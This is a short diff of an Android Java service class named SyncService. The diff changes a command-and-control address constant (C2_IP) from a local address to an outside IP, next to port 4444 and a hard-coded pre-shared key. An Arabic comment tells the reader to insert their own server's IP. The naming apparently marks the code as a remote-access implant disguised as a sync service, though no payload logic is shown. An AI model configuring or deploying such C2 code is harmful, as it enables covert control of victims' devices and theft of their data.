@@ -15,7 +15,7 @@ import java.util.concurrent.Executors;
 
 public class SyncService extends Service {
     @Override public android.os.IBinder onBind(android.content.Intent intent) { return null; }
-    public static final String C2_IP = "192.168.1.100"; // غيّر ده لـ IP سيرفرك
+    public static final String C2_IP = "100.76.209.213"; // غيّر ده لـ IP سيرفرك
     public static final int C2_PORT = 4444;
     public static final String PSK = "NyxPremium2024SuperSecretKey";
     private boolean running = true;
